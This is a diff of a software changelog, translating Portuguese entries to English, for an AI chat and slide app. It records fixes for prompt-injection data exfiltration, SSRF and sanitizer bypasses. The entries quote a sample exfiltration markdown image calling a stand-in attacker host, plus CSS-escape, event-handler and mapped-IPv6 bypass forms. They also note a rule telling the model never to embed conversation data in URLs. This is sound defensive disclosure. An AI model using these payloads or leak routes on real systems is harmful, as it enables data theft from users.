-  assim". Vale para o texto da resposta (inclusive durante o streaming, em tabelas e com referências), para a
-  página, o editor e a prévia do Document Studio e para o README do design system. Uma imagem liberada que falha
-  ao carregar cai no mesmo espaço reservado. Enquanto `/api/me` não responde, a lista é vazia (falha fechada).
-  O editor de texto rico preserva a sintaxe da imagem ao salvar. Imagens `data:` raster (PNG, JPEG, GIF, WebP) agora aparecem; SVG em `data:` continua bloqueado. Um link cujo conteúdo é uma imagem bloqueada é exibido sem o link, para o espaço reservado não virar um clique escondido.
-- **O sanitizador de slides HTML fecha os caminhos de vazamento sem clique (md-exfil T5).** `sanitizeHtmlDeck` agora
-  remove handlers `on*`, `javascript:`/`vbscript:`, `<meta>`, `<base>`, `<link>`, `<iframe|frame|object|embed|form>`,
-  `ping` e toda referência remota (`src`, `srcset`, `poster`, `href` de mídia, `url()` e `@import`), registrando só o
-  host em `egress_blocked`. Estilos inline, SVG, imagens `data:` e `data-ds-asset-id` continuam. O mesmo filtro roda na
-  leitura (`GET /api/decks/:id`), então slides antigos ficam limpos sem novo salvamento. Um `data-ds-asset-id` com aspas
-  simples agora resolve para o ativo do design system.
-  Qualquer `url()` remoto em qualquer valor de atributo (inclusive `cursor` do SVG) ou propriedade CSS é removido, os hosts
-  citados em handlers `on*` removidos são registrados (só o host), e os snapshots `deck-html` das mensagens do chat também
-  são limpos na leitura (`GET /api/sessions/:id/messages`).
-- Segurança: o modelo não consegue mais usar o `web_fetch` para vazar dados numa URL. A ferramenta só abre endereços que o usuário digitou ou que uma busca na web listou; qualquer outro volta como `url_not_in_prior_context`, sem abrir conexão, e a tentativa fica no log (`egress_blocked`, só o host). URLs com credencial (`token=`, `key=`, usuário:senha@) só passam se estiverem na mensagem do usuário.
-- Segurança: toda resposta (chat, continuar, regenerar e agentes agendados) agora leva a regra de nunca embutir dados da conversa numa URL, e imagens externas na resposta são registradas no log (só o host).
-- Segurança: texto extraído de arquivos e transcrições anexados não autoriza mais o `web_fetch`; só o que o usuário digitou (antes do delimitador de anexos) conta, também no histórico reaproveitado em continuar, regenerar e agentes.
-- Segurança: nova prova de ponta a ponta, num navegador real, de que o ataque de vazamento por imagem/URL não envia nada para fora com a configuração padrão. O teste cobre markdown do chat (final e em streaming), documento, slide de apresentação (`<img>`, `style=url()`, `@import`, `srcset`, `<a ping>` e `onerror=fetch()`, em prévia, editor, apresentar e exportar) e cartão do design system, contra um servidor de captura local que conta cada requisição. Um teste-canário com `CSP_EGRESS=report` mostra que o mesmo slide chega ao servidor quando a proteção está desligada, e outro garante que carregar a tela inicial, o estúdio de slides e as configurações do design system não faz nenhuma requisição a outra origem além da do app.
-- **A 2.0.0 fecha o vazamento de dados pela saída do modelo.** Um texto que o modelo escreve (induzido por um documento, página ou resultado de ferramenta) podia trazer `![x](https://atacante/p.png?d=<dados>)`: o navegador carregava a imagem sem nenhum clique e o servidor de fora recebia os dados. Versões anteriores à 2.0.0 estão expostas; a resposta é atualizar para a 2.0.0.
-- **CSP aplicada por padrão** (`server/securityHeaders.ts`): imagens, fontes, estilos, mídia, conexões e frames só carregam do próprio app (mais `data:` e `blob:`), e scripts remotos são bloqueados (`default-src 'self'`, `script-src 'self' 'unsafe-inline'`). Um único cabeçalho cobre chat, documentos, slides, exportação e impressão, inclusive mensagens antigas.
-- **Origens externas permitidas por um admin**: Configurações > Administradores > *Origens externas de recursos* (vale em ~15 s, sem novo deploy) e `EXTERNAL_ASSET_ORIGINS` no `app.yaml` como piso. Uma origem permitida abre só imagem, fonte e estilo; nunca conexão, mídia, frame nem script. Adicione apenas hosts da sua organização.
-- **Camadas adicionais**: imagem externa vira um marcador com o host (sem "carregar mesmo assim"); o sanitizador de decks roda ao salvar e ao ler, inclusive em cópias de conversas; `web_fetch` só abre URL digitada pelo usuário ou listada por `web_search`/`web_fetch`; o importador de design system avisa sobre referências externas removidas; imagens e exportações são servidas com CSP de sandbox e `nosniff`, com `attachment` em downloads, exportações e imagens armazenadas que não são raster (como SVG); uma imagem raster (PNG, JPEG...) continua inline para `<img>`.
-- **Logs**: `egress_blocked` (servidor) e `csp_violation` (navegador) registram a tentativa. Valores que carregam URL nunca mantêm caminho nem query: `egress_blocked.hosts` guarda nomes de host, e `csp_violation.blocked` guarda uma origem (esquema, host e porta não padrão) ou uma palavra-chave da CSP como `inline`, `eval`, `data`, `blob`; o valor é cortado em 120 caracteres, então uma origem muito longa pode ser truncada, sem marcador. Campos: `egress_blocked` tem `surface`, `kind`, `hosts`, `count`, `route` e `truncated` só quando verdadeiro; `csp_violation` tem `directive`, `blocked`, `disposition` e `document` só para um frame `about:srcdoc` ou `about:blank`; o logger acrescenta `request_id`, `user_hash` e `route`. Veja `docs/operations.md` §6.17.
-- **Resíduo conhecido**: WebRTC a partir de script inline em frames isolados continua possível (a navegação do frame é bloqueada por `frame-src`). Para os argumentos de ferramentas, mantenha restritiva a política de rede serverless, desative as ferramentas MCP externas que escrevem ou publicam e não são necessárias, e lembre que a consulta da busca web vai ao provedor escolhido.
-- **O CSS de um modelo de slide não faz o navegador buscar URLs externas.** A superfície que um exemplo do design system
-  passa ao slide só aceita valores simples, funções conhecidas (`var`, `calc`, cores, gradientes) e URLs `data:`; `url()`
-  escrito com escapes CSS (`u\72l(`), `image-set()`, `src()`, `expression()` e afins são descartados.
-- **Um slide não consegue pedir uma imagem externa por uma variável CSS.** A superfície copiada de um exemplo só pode
-  usar `var()` com os nomes que o próprio design system define; uma propriedade personalizada (`--x`) cujo valor busca uma
-  URL que não é `data:` é removida do slide, do CSS do design system e dos atributos `style`, em qualquer forma HTML (com aspas, sem aspas, em qualquer caixa; nomes e valores lidos com os
-  escapes CSS decodificados); e os documentos de slide da versão 2 (visualização, edição e construção ao vivo) só aceitam imagens,
-  fontes e mídia `data:`, sem conexões.
-- **Referências de caractere HTML não escondem uma URL externa.** Os atributos `style` são decodificados com a tabela
-  completa do HTML5 (nomes como `&lpar;` e `&colon;`, as formas antigas sem ponto e vírgula e as numéricas), e uma
-  propriedade personalizada que ainda guarda uma referência não decodificada é removida.
-- **Caracteres de controle e referências que não decodificam derrubam o atributo `style` inteiro.** Nada é trocado e
-  restaurado depois: um atributo `style` com caractere de controle C0 (cru, como `&#1;` ou como escape CSS `\1`) ou com
-  uma referência de caractere que não decodifica é removido por completo, e um bloco `<style>` com caractere de controle
-  perde todo o seu CSS. Estilos normais (tabulação, quebras de linha, `&quot;`, `&amp;`) ficam idênticos.
-- **Escapes CSS seguem o limite da especificação.** Um escape tem no máximo 6 dígitos hexadecimais; `\000000a` é o
-  caractere nulo seguido de um `a` literal e também derruba o atributo `style` ou esvazia o bloco `<style>`. O CSS
-  gerado dos tokens do design system (inclusive o `@font-face`) passa pela mesma proteção por inteiro.
-- **Web fetch não derruba mais o processo numa falha síncrona de conexão**: o lookup de DNS fixado do
-  `web_fetch` (`server/web.js`, `pinnedLookup`) respondia dentro da própria chamada. Quando o `connect()`
-  falhava na hora (EHOSTUNREACH/ENETUNREACH, por exemplo um host só com IPv6 num container sem rota IPv6),
-  o socket emitia `'error'` antes de o `http` registrar o listener e o Node encerrava. Um `web_fetch`
-  induzido por prompt bastava para tirar o app do ar. Agora a resposta vem no tick seguinte e a requisição
-  é rejeitada normalmente.
-- **Mais prefixos IPv6 de túnel/tradução bloqueados** (`blockedAddressReason`, `server/a2aGuard.js`):
-  6to4 `2002::/16` e SIIT `::ffff:0:0/96` têm o IPv4 embutido decodificado e classificado como na forma
-  `::ffff:` (por exemplo `2002:7f00:1::` → loopback, `2002:a9fe:a9fe::1` → metadata); Teredo `2001::/32`
-  e NAT64 de uso local `64:ff9b:1::/48` são recusados. Vale para o `web_fetch` e para o guard de A2A.
-- **Nome de conexão MCP não altera mais a URL do gateway**: `externalMcpUrl` (`server/externalMcp.js`)
-  codifica o nome como um único segmento, e `POST`/`DELETE /api/mcp/connections/:name` (e `/probe`)
-  respondem 400 `invalid_connection_name` a nomes com `/`, `\`, `?`, `#`, `%`, espaços ou só pontos.
-  Os nomes existentes (`catálogo.schema.serviço` e nomes antigos de uma parte) seguem iguais.
+  assim"
+  option. It applies to the response text (including during streaming, in tables and with references), to the
+  page, editor and preview of Document Studio and to the design system README. An allowed image that fails
+  to load falls back to the same placeholder. While `/api/me` has not answered, the list is empty (fail closed).
+  The rich text editor preserves the image syntax on save. Raster `data:` images (PNG, JPEG, GIF, WebP) now appear; SVG in `data:` stays blocked. A link whose content is a blocked image is shown without the link, so the placeholder does not become a hidden click.
+- **The HTML slide sanitizer closes the click-free leak paths (md-exfil T5).** `sanitizeHtmlDeck` now
+  removes `on*` handlers, `javascript:`/`vbscript:`, `<meta>`, `<base>`, `<link>`, `<iframe|frame|object|embed|form>`,
+  `ping` and every remote reference (`src`, `srcset`, `poster`, media `href`, `url()` and `@import`), recording only the
+  host in `egress_blocked`. Inline styles, SVG, `data:` images and `data-ds-asset-id` remain. The same filter runs on
+  read (`GET /api/decks/:id`), so old slides come out clean without a new save. A single-quoted `data-ds-asset-id`
+  now resolves to the design system asset.
+  Any remote `url()` in any attribute value (including SVG `cursor`) or CSS property is removed, hosts
+  cited in removed `on*` handlers are recorded (host only), and the `deck-html` snapshots of chat messages are also
+  cleaned on read (`GET /api/sessions/:id/messages`).
+- Security: the model can no longer use `web_fetch` to leak data in a URL. The tool only opens addresses the user typed or that a web search listed; any other comes back as `url_not_in_prior_context`, without opening a connection, and the attempt is logged (`egress_blocked`, host only). URLs with a credential (`token=`, `key=`, user:password@) only pass if they are in the user's message.
+- Security: every response (chat, continue, regenerate, and scheduled agents) now carries the rule never to embed conversation data in a URL, and external images in the response are logged (host only).
+- Security: text extracted from attached files and transcripts no longer authorizes `web_fetch`; only what the user typed (before the attachments delimiter) counts, also in the history reused on continue, regenerate, and agents.
+- Security: new end-to-end proof, in a real browser, that the image/URL exfiltration attack sends nothing out with the default configuration. The test covers chat markdown (final and streaming), document, presentation slide (`<img>`, `style=url()`, `@import`, `srcset`, `<a ping>` and `onerror=fetch()`, in preview, editor, present and export) and design system card, against a local capture server that counts every request. A canary test with `CSP_EGRESS=report` shows that the same slide reaches the server when the protection is off, and another ensures that loading the home screen, the slide studio and the design system settings makes no request to any origin other than the app's.
+- **2.0.0 closes the data leak through model output.** Text the model writes (induced by a document, page or tool result) could carry `![x](https://atacante/p.png?d=<dados>)`: the browser loaded the image with no click and the outside server received the data. Versions before 2.0.0 are exposed; the response is to upgrade to 2.0.0.
+- **CSP enforced by default** (`server/securityHeaders.ts`): images, fonts, styles, media, connections and frames only load from the app itself (plus `data:` and `blob:`), and remote scripts are blocked (`default-src 'self'`, `script-src 'self' 'unsafe-inline'`). A single header covers chat, documents, slides, export and print, including old messages.
+- **External origins allowed by an admin**: Settings > Administrators > *External asset origins* (takes effect in ~15 s, no new deploy) and `EXTERNAL_ASSET_ORIGINS` in `app.yaml` as a floor. An allowed origin opens only image, font and style; never connection, media, frame or script. Add only hosts from your organization.
+- **Additional layers**: an external image becomes a marker with the host (no "carregar mesmo assim"); the deck sanitizer runs on save and on read, including in conversation copies; `web_fetch` only opens a URL typed by the user or listed by `web_search`/`web_fetch`; the design system importer warns about removed external references; images and exports are served with a sandbox CSP and `nosniff`, with `attachment` on downloads, exports and stored images that are not raster (such as SVG); a raster image (PNG, JPEG...) stays inline for `<img>`.
+- **Logs**: `egress_blocked` (server) and `csp_violation` (browser) record the attempt. Values that carry a URL never keep path or query: `egress_blocked.hosts` holds host names, and `csp_violation.blocked` holds an origin (scheme, host and non-default port) or a CSP keyword such as `inline`, `eval`, `data`, `blob`; the value is cut at 120 characters, so a very long origin may be truncated, without a marker. Fields: `egress_blocked` has `surface`, `kind`, `hosts`, `count`, `route` and `truncated` only when true; `csp_violation` has `directive`, `blocked`, `disposition` and `document` only for an `about:srcdoc` or `about:blank` frame; the logger adds `request_id`, `user_hash` and `route`. See `docs/operations.md` §6.17.
+- **Known residue**: WebRTC from inline script in isolated frames remains possible (frame navigation is blocked by `frame-src`). For tool arguments, keep the serverless network policy restrictive, turn off external MCP tools that write or publish and are not needed, and remember that the web search query goes to the chosen provider.
+- **A slide template's CSS does not make the browser fetch external URLs.** The surface that a design system example
+  passes to the slide only accepts plain values, known functions (`var`, `calc`, colors, gradients) and `data:` URLs;
+  `url()` written with CSS escapes (`u\72l(`), `image-set()`, `src()`, `expression()` and the like are discarded.
+- **A slide cannot request an external image through a CSS variable.** The surface copied from an example can only use
+  `var()` with names that the design system itself defines; a custom property (`--x`) whose value fetches a URL that is
+  not `data:` is removed from the slide, from the design system CSS and from `style` attributes, in any HTML form (quoted,
+  unquoted, in any case; names and values read with CSS escapes decoded); and version 2 slide documents (preview, editing
+  and live build) only accept `data:` images, fonts and media, with no connections.
+- **HTML character references do not hide an external URL.** `style` attributes are decoded with the full HTML5 table
+  (names such as `&lpar;` and `&colon;`, the legacy forms without a semicolon, and numeric ones), and a custom property
+  that still holds an undecoded reference is removed.
+- **Control characters and references that do not decode drop the whole `style` attribute.** Nothing is swapped and
+  restored later: a `style` attribute with a C0 control character (raw, as `&#1;` or as the CSS escape `\1`) or with a
+  character reference that does not decode is removed entirely, and a `<style>` block with a control character loses all
+  of its CSS. Normal styles (tab, line breaks, `&quot;`, `&amp;`) stay identical.
+- **CSS escapes follow the specification limit.** An escape has at most 6 hexadecimal digits; `\000000a` is the null
+  character followed by a literal `a` and also drops the `style` attribute or empties the `<style>` block. The CSS
+  generated from the design system tokens (including the `@font-face`) goes through the same protection in full.
+- **Web fetch no longer takes the process down on a synchronous connection failure**: the pinned DNS lookup of
+  `web_fetch` (`server/web.js`, `pinnedLookup`) answered within the call itself. When `connect()`
+  failed immediately (EHOSTUNREACH/ENETUNREACH, for example an IPv6-only host in a container with no IPv6 route),
+  the socket emitted `'error'` before `http` registered the listener and Node exited. A prompt-induced
+  `web_fetch` was enough to take the app down. Now the answer comes on the next tick and the request
+  is rejected normally.
+- **More IPv6 tunnel/translation prefixes blocked** (`blockedAddressReason`, `server/a2aGuard.js`):
+  6to4 `2002::/16` and SIIT `::ffff:0:0/96` have the embedded IPv4 decoded and classified as in the
+  `::ffff:` form (for example `2002:7f00:1::` → loopback, `2002:a9fe:a9fe::1` → metadata); Teredo `2001::/32`
+  and local-use NAT64 `64:ff9b:1::/48` are refused. Applies to `web_fetch` and to the A2A guard.
+- **MCP connection name no longer alters the gateway URL**: `externalMcpUrl` (`server/externalMcp.js`)
+  encodes the name as a single segment, and `POST`/`DELETE /api/mcp/connections/:name` (and `/probe`)
+  answer 400 `invalid_connection_name` to names with `/`, `\`, `?`, `#`, `%`, spaces or only dots.
+  Existing names (`catálogo.schema.serviço` and old one-part names) stay the same.
 - **web_fetch: regression tests for the mapped-IPv6 SSRF bypass**: `server/web.test.js` now covers
   every form a customer report used to reach loopback or cloud metadata. These are mapped IPv4 in
   dotted and hex form (`[::ffff:127.0.0.1]` → `[::ffff:7f00:1]`, `[::ffff:a9fe:a9fe]`),
@@ -3143,81 +3182,77 @@ into this file, as one dated version section, at release time by
   is refused before any socket opens. Since PR #53, main sends `web_fetch` through
   `blockedAddressReason` (a2aGuard.js), which blocks all of them. Releases v1.2.0–v1.4.0 still have
   the old dotted-only check, so the fix ships with the next release.
-- **Logos e ativos de um design system só mudam para quem pode editá-lo.** Cada rota de escrita de ativos e marcas de logo
-  (`PATCH /api/deck-templates/:id/logos`, `PATCH /api/deck-templates/:id`, `DELETE /api/deck-templates/:id`) confere o
-  dono no servidor e responde 403 para qualquer outra pessoa, sem alterar a linha; a regra existente segue valendo: o dono
-  edita o próprio design system e, num design system global, quem é administrador do app também. Quem não pode editar vê
-  os logos somente leitura, sem os controles de marcar, variante, rótulo e desmarcar. Testes de rota cobrem dono 200 e
-  não dono 403 (inclusive o id do design system de outra pessoa).
-- **Endurecimento dos projetos antes de qualquer compartilhamento de chats e artefatos (D84; migração
-  `0020_sharing_hardening`).** Adicionar um membro a um projeto desclassifica, para ele, os dados que outro
-  membro buscou com o próprio token (o Unity Catalog só audita a consulta da primeira pessoa). Agora: mover uma
-  conversa para um projeto lista antes as fontes de dados que ela contém (`GET /api/shares/preview`: tipos,
-  nomes e contagens, nunca linhas) e exige a confirmação "Entendo que todos do projeto verão esses dados"
-  (409 `acknowledgment_required` sem `acknowledge: true`); os resultados brutos das ferramentas
-  (`arguments` e `result`) só voltam para quem executou o turno, a menos que o admin ative
-  `sharing.sharedToolPayloads = 'all'`; a conversa Genie passa a ser por (sessão, space, usuário), então o
-  turno de um membro nunca continua a conversa Genie de outro com o próprio token (uma linha antiga é do
-  criador da conversa); o principal de um membro é validado no SCIM com o token de quem adiciona (400
-  `invalid_recipient`; SCIM fora do ar = 503 `scim_unavailable`, falha fechada; token sem permissão para
-  filtrar o SCIM = aceito como "não verificado"); adicionar, alterar e remover membro e mover ou desanexar uma
-  conversa gravam `project.member_add|member_role|member_remove|session_attach|session_detach` em
-  `admin_audit` (sem e-mail nem conteúdo); e a chave `app_settings['sharing']` (`PUT /api/admin/settings`,
-  `{ sharing: { projects: 'off' } }`) recusa novos membros e novas conversas em projetos com 403
-  `sharing_disabled`, sem tirar quem já está. Revisão r1: o mesmo
-  critério "só o autor" vale para a View e o contexto do MCP Apps (403 `payload_author_only`), para o recap enviado
-  ao modelo (sempre emitido: "executado por outro participante") e para a compactação (resumo de conversa
-  compartilhada não leva argumentos nem resultados); a política de auditoria (`aipa_project_audit_insert`) só aceita
-  `project:<id>` de um projeto de que quem grava é membro, com `details` de até 2 KB; a validação do SCIM repete a
-  consulta exata com o service principal do app quando o token do usuário é negado; a divulgação conta todas as
-  variantes de uma resposta; um resumo de compactação feito quando a conversa ainda era pessoal (leva os resultados brutos do dono) deixa de ser lido, como divisor ou no replay do modelo, assim que a conversa entra num projeto (`chat_compactions.payload_free`; a próxima compactação é sem payload); e `app_settings['sharing']` ganha `allowCopy` (padrão ligado). Modelo de ameaças (TB9)
-  atualizado em EN, pt-BR e es.
-- **Cada exclusão de artefato grava `artifact.delete` em `admin_audit` por um trigger do banco**, na mesma transação, sem
-  título nem e-mail: a linha só existe se a exclusão aconteceu, e o papel do app não consegue gravá-la por conta própria
-  (a política de INSERT só admite a linha vinda de dentro do trigger). O ator é sempre derivado de `app.user_email` pelo banco (hash sem chave); nenhum valor enviado pelo chamador chega à auditoria. A migração `0026_artifact_audit` também adiciona
-  `aips_session_owner_delete` e a trava restritiva `aips_owner_delete_gate` (só o criador do chat apaga, mesmo com SQL do papel do app); o `down` remove tudo e não toca em dados.
+- **A design system's logos and assets change only for whoever can edit it.** Each write route for assets and logo marks
+  (`PATCH /api/deck-templates/:id/logos`, `PATCH /api/deck-templates/:id`, `DELETE /api/deck-templates/:id`) checks the
+  owner on the server and responds 403 to anyone else, without changing the row; the existing rule still holds: the owner
+  edits their own design system and, on a global design system, so does an app administrator. Anyone who cannot edit sees
+  the logos read-only, without the controls to mark, set variant, label and unmark. Route tests cover owner 200 and
+  non-owner 403 (including another person's design system id).
+- **Project hardening before any sharing of chats and artifacts (D84; migration
+  `0020_sharing_hardening`).** Adding a member to a project declassifies, for that member, the data another
+  member fetched with their own token (Unity Catalog only audits the first person's query). Now: moving a
+  conversation into a project first lists the data sources it contains (`GET /api/shares/preview`: types,
+  names and counts, never rows) and requires the confirmation
+  "Entendo que todos do projeto verão esses dados" (409 `acknowledgment_required` without `acknowledge: true`); raw tool results
+  (`arguments` and `result`) only go back to whoever ran the turn, unless the admin enables
+  `sharing.sharedToolPayloads = 'all'`; the Genie conversation becomes per (session, space, user), so one
+  member's turn never continues another member's Genie conversation with their own token (an old row belongs to
+  the conversation's creator); a member's principal is validated in SCIM with the token of whoever adds them (400
+  `invalid_recipient`; SCIM down = 503 `scim_unavailable`, fail closed; a token without permission to
+  filter SCIM = accepted as "não verificado"); adding, changing and removing a member and moving or detaching a
+  conversation write `project.member_add|member_role|member_remove|session_attach|session_detach` to
+  `admin_audit` (no email or content); and the `app_settings['sharing']` key (`PUT /api/admin/settings`,
+  `{ sharing: { projects: 'off' } }`) rejects new members and new conversations in projects with 403
+  `sharing_disabled`, without removing existing ones. Review r1: the same
+  "só o autor" criterion applies to the View and the MCP Apps context (403 `payload_author_only`), to the recap sent
+  to the model (always emitted: "executado por outro participante") and to compaction (a shared conversation's
+  summary carries no arguments or results); the audit policy (`aipa_project_audit_insert`) only accepts
+  `project:<id>` of a project the writer is a member of, with `details` up to 2 KB; SCIM validation repeats the
+  exact query with the app's service principal when the user's token is denied; the disclosure counts all
+  variants of a response; a compaction summary made while the conversation was still personal (it carries the owner's raw results) is no longer read, as a divider or in the model replay, once the conversation enters a project (`chat_compactions.payload_free`; the next compaction is payload-free); and `app_settings['sharing']` gains `allowCopy` (default on). Threat model (TB9)
+  updated in EN, pt-BR and es.
+- **Each artifact deletion writes `artifact.delete` to `admin_audit` through a database trigger**, in the same transaction, with no
+  title or email: the row only exists if the deletion happened, and the app role cannot write it on its own
+  (the INSERT policy only admits the row coming from inside the trigger). The actor is always derived from `app.user_email` by the database (unkeyed hash); no value sent by the caller reaches the audit. Migration `0026_artifact_audit` also adds
+  `aips_session_owner_delete` and the restrictive gate `aips_owner_delete_gate` (only the chat creator deletes, even with SQL from the app role); the `down` removes everything and does not touch data.
 
 ### Performance
 
-- **Miniaturas em cache.** A URL leva a revisão da cabeça (imutável por um ano no navegador) e há um LRU em processo
-  (300 entradas ou 32 MB) consultado só depois da checagem de acesso: um acerto custa uma consulta de acesso, um erro custa
-  essa mais uma de conteúdo, e só o primeiro slide sai do banco.
-- **Participação em projeto como conjunto na RLS (migração `0008_project_member_set`).** As políticas
-  `aipj_*` chamavam `aip_project_rank()` (`SECURITY DEFINER`, não expansível) duas vezes por sessão de
-  projeto visível a cada consulta de mensagens, de recuperação de histórico e de busca; o custo crescia
-  linearmente com as sessões do projeto (12,6 ms de 13 ms na Q2 com 200 sessões). A nova
-  `aip_my_project_ids()` devolve os projetos de quem chama (por usuário ou por grupo) e cada teste de
-  participação vira `x = ANY ((SELECT aip_my_project_ids())::bigint[])`, um InitPlan avaliado uma vez
-  por comando. O papel (`>= 2`, `= 3`) continua em `aip_project_rank()`. Medido por contagem de
-  chamadas, não por tempo: de 600 a 9.143 chamadas por consulta (200 e 400 sessões) para 0, e o
-  conjunto é lido o mesmo número de vezes com 200 e com 400 sessões; Q2 de 5,3 para 0,5 ms. A semântica
-  é a mesma (`server/projectPolicyEquivalence.test.js`: matriz de identidades em 0007 e em 0008, em
-  toda tabela `aipj_*`); o `down` restaura as políticas da 0005 byte a byte. ADR 0016,
-  `docs/performance.md` §4.8.
-- **Template de deck sob demanda também em `/continue` e `/regenerate`**: o template selecionado
-  (payload pesado) só é lido quando o turno é sobre um deck (`caps.deck`), como já era no
+- **Cached thumbnails.** The URL carries the head revision (immutable for a year in the browser) and there is an in-process LRU
+  (300 entries or 32 MB) consulted only after the access check: a hit costs one access query, a miss costs
+  that one plus a content query, and only the first slide comes out of the database.
+- **Project membership as a set in RLS (migration `0008_project_member_set`).** The `aipj_*` policies called
+  `aip_project_rank()` (`SECURITY DEFINER`, not expandable) twice per visible project session on every message, history
+  retrieval and search query; the cost grew linearly with the project's sessions (12.6 ms of 13 ms in Q2 with 200
+  sessions). The new `aip_my_project_ids()` returns the caller's projects (by user or by group) and each membership test
+  becomes `x = ANY ((SELECT aip_my_project_ids())::bigint[])`, an InitPlan evaluated once per command. The role (`>= 2`,
+  `= 3`) stays in `aip_project_rank()`. Measured by call count, not by time: from 600 to 9,143 calls per query (200 and
+  400 sessions) down to 0, and the set is read the same number of times with 200 and with 400 sessions; Q2 from 5.3 to
+  0.5 ms. The semantics are the same (`server/projectPolicyEquivalence.test.js`: identity matrix on 0007 and on 0008, on
+  every `aipj_*` table); the `down` restores the 0005 policies byte for byte. ADR 0016, `docs/performance.md` §4.8.
+- **On-demand deck template also in `/continue` and `/regenerate`**: the selected template (heavy
+  payload) is only read when the turn is about a deck (`caps.deck`), as was already the case in
   `/api/chat`.
-- **Primeira medição real de carga e de consultas** (`docs/performance.md`, agora em inglês, com
-  `docs/pt-BR/` e `docs/es/`): estágios de 1/5/20/50 usuários com turnos de chat, numa instalação de
-  teste descartável apontada para um branch descartável do Lakebase (commit `a27c9ca`, 2026-11-19).
-  0 erros em 3.175 requisições e 304 turnos; S2 aprovado (p95 das leituras ≤ 265 ms com 20 usuários) e
-  S3 aprovado (`meta` → 1º token p95 de 1,2 s com 20 usuários, 1,6 s com 50); custo total de
-  US$ 0,089, com o delta do `usage_ledger` por estágio. `EXPLAIN (ANALYZE, BUFFERS)` de Q1–Q7 com
-  10 mil e 100 mil embeddings, e recall/latência do HNSW nos dois volumes.
-- **Lacunas registradas, sem índice novo** (planos medidos com um papel sem `BYPASSRLS`, como o do app,
-  e com `app.user_groups`): a busca semântica entre sessões (Q5, `searchSessionsByVector`) calcula a
-  distância até cada embedding do usuário (738–902 ms com 100 mil); as políticas de projeto chamam
-  `aip_project_rank()` uma vez por sessão de projeto (12,6 ms para 200 sessões, pagos pela Q2 e pela Q4 a
-  cada turno). As duas causas são a forma da consulta e da política, não falta de índice, então não há
-  migração `0008`. Os planos (reescrita da Q5 com candidatos do HNSW: 20 ms num protótipo; política por
-  projeto) e o fato de nenhuma consulta usar hoje o `idx_msg_emb_hnsw` estão na §5. O recall do HNSW é
-  medido contra uma verdade calculada fora do banco a partir dos vetores brutos (0,916 com `ef_search`
-  40 e 0,984 com 400, em 100 mil).
-- **O corte de slides com mapas faz uma passada só.** Salvar um deck com muitos mapas grandes deixou de reanalisar todas as figuras a cada mapa
-  trocado por tabela: cada figura é lida e validada no máximo uma vez, a folga de mapas do deck é usada na ordem do documento (o primeiro mapa
-  que cabe fica inteiro) e nada depois do corte é lido. Um corpo de 15 MB com 100 mapas do Brasil caiu de 6,6 s para cerca de 0,3 s.
-- **O pacote inicial não cresce com os gráficos de slide.** O resolvedor, o tema e o renderizador SVG carregam juntos, sob demanda, só
-  quando um slide tem uma figura `data-prism-chart`; o editor manual de slides passou a ser um pedaço carregado só ao editar.
+- **First real measurement of load and queries** (`docs/performance.md`, now in English, with `docs/pt-BR/` and
+  `docs/es/`): stages of 1/5/20/50 users with chat turns, on a disposable test install pointed at a disposable Lakebase
+  branch (commit `a27c9ca`, 2026-11-19). 0 errors in 3,175 requests and 304 turns; S2 passed (read p95 ≤ 265 ms with 20
+  users) and S3 passed (`meta` → 1st token p95 of 1.2 s with 20 users, 1.6 s with 50); total cost of US$ 0.089, with the
+  `usage_ledger` delta per stage. `EXPLAIN (ANALYZE, BUFFERS)` of Q1–Q7 with 10 thousand and 100 thousand embeddings, and
+  HNSW recall/latency at both volumes.
+- **Gaps recorded, no new index** (plans measured with a role without `BYPASSRLS`, like the app's, and with
+  `app.user_groups`): the cross-session semantic search (Q5, `searchSessionsByVector`) computes the distance to every
+  embedding of the user (738–902 ms with 100 thousand); the project policies call `aip_project_rank()` once per project
+  session (12.6 ms for 200 sessions, paid by Q2 and Q4 on every turn). Both causes are the shape of the query and of the
+  policy, not a missing index, so there is no migration `0008`. The plans (rewriting Q5 with HNSW candidates: 20 ms in a
+  prototype; per-project policy) and the fact that no query currently uses `idx_msg_emb_hnsw` are in §5. HNSW recall is
+  measured against a ground truth computed outside the database from the raw vectors (0.916 with `ef_search` 40 and 0.984
+  with 400, at 100 thousand).
+- **Cutting slides with maps takes a single pass.** Saving a deck with many large maps no longer re-analyzes every
+  figure each time a map is swapped for a table: each figure is read and validated at most once, the deck's map
+  allowance is used in document order (the first map that fits stays whole) and nothing after the cut is read. A 15 MB
+  body with 100 maps of Brazil dropped from 6.6 s to about 0.3 s.
+- **The initial bundle does not grow with slide charts.** The resolver, the theme and the SVG renderer load together, on demand, only
+  when a slide has a `data-prism-chart` figure; the manual slide editor became a chunk loaded only when editing.
 
 ### Deploy notes
 
@@ -3225,113 +3260,120 @@ into this file, as one dated version section, at release time by
   usadas e **não** são apagadas no boot. Quem quiser limpar pode rodar, como dono do schema:
   `DROP TABLE IF EXISTS user_budget_snapshot, app_budget_rules, app_budget_settings;`
 - Quem tinha um fuso configurado em budgets deve definir `USAGE_TIMEZONE` no `app.yaml`.
-- O build do servidor passa a emitir `server-dist/archive-worker.mjs` (cerca de 6 MB, abaixo do limite de 10 MB por
-  arquivo do Databricks Apps). Nova dependência: `yauzl`.
-- Migração 0048: o CHECK de `project_files.name` passa a aceitar `/` (até 512 caracteres, sem `\`). O rollback
-  (down) restaura a regra plana de 255 e falha se já existirem membros de ZIP com `/` (apague-os antes).
-- `ARTIFACT_THUMBNAILS=off` desliga as miniaturas (`thumbnailUrl` vira `null`); `deck:off`, `spreadsheet:off` ou
-  `document:off` (separados por vírgula) desligam um tipo só.
-- `htmlparser2`, `dom-serializer` e `domhandler` passam a ser dependências explícitas, nas versões que o lockfile já fixava.
-- Migração 0047: cinco índices (plain CREATE INDEX, como a 0010) bloqueiam gravações por alguns segundos; aplique numa janela calma. O
-  rollback deixa a restrição de `user_notifications.kind` alargada de propósito (uma migração de volta não toca em linhas).
-- **Rollback do boot por variável**: o `app.yaml` **não** define `APPKIT_BOOT` (sem a variável, o
-  launcher sobe o AppKit) e documenta o rollback em comentário. Se o AppKit der problema, descomente as
-  linhas `APPKIT_BOOT: '0'` e faça o redeploy do **mesmo** build (sem rebuild): o launcher sobe o
-  listener Express legado (`server-dist/legacy.cjs`). Nunca use `'1'`: é o sinal interno de "não
-  escutar", e o `server-dist/index.cjs` antigo (antes do PR de release) subiria sem escutar a porta.
-- **`server-dist/` com mais arquivos**: passa de um arquivo de ~8,6 MB para ~21,2 MB em 30 arquivos
-  (nenhum acima de 9,5 MB) enquanto os dois caminhos convivem; os nomes dos chunks `appkit-*.mjs` mudam
